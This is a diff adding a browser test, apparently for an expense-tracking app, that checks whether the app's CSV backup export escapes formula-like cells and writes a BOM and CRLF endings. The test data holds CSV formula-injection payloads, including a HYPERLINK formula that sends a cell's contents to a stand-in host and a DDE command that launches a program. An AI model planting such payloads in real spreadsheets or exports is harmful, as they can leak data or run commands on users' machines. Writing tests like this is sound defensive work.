@@ -391,6 +391,25 @@ try:
       check('B108 the phone sends its Travel answer to the sheet', (sh.ctx or {}).get('travel117') == 'kept', sh.ctx and sh.ctx.get('travel117'))
       c.close()
 
+    # ---------- B117: Settings › Backup › Download as a spreadsheet (CSV) has the same formula protection and BOM as the Activity export ----------
+    if want('B117'):
+      bad = [ent('c1', 1, 1920, 'personal', '=HYPERLINK("http://example.invalid/?"&A1,"Refund")', note='+SUM(1,2)'),
+             ent('c2', 2, 250, 'personal', '@SUM(1)', person='=1+2', sub="=cmd|' /C calc'!A0"),
+             ent('c3', 3, 300, 'personal', '\t=1+1'), ent('c4', 4, 500, 'personal', 'Chai at Café', note='-minus')]
+      c, pg = phone(None, entries=bad)
+      settings_sec(pg, 'sheet')
+      pg.evaluate("()=>{const d=document.querySelector('#layer details');if(d)d.open=true}")
+      with pg.expect_download() as dl: pg.evaluate("()=>document.querySelector('#layer [data-act=csv]').click()")
+      raw = open(dl.value.path(), 'rb').read(); txt = raw.decode('utf-8-sig')
+      import csv as _csv, io as _io
+      rows = list(_csv.reader(_io.StringIO(txt)))
+      risky = [v for r in rows[1:] for v in r[:17] if v[:1] in ('=', '+', '-', '@', '\t', '\r')]
+      check('B117 no cell in the CSV starts like a formula', not risky, risky)
+      check('B117 …it starts with a BOM, so ₹ and é come out right in Excel', raw[:3] == b'\xef\xbb\xbf', raw[:12])
+      check('B117 …lines end with CRLF', b'\r\n' in raw and raw.count(b'\r\n') >= len(rows) - 1, raw.count(b'\r\n'))
+      check('B117 …the text is kept (with a \' in front) and amounts stay numbers', any(r[10] == "'@SUM(1)" for r in rows) and all(r[6].replace('.', '').isdigit() for r in rows[1:]) and 'Café' in txt, [r[6] for r in rows[1:]])
+      c.close()
+
     check('no page errors', not errs, errs)
     b.close()
 finally:
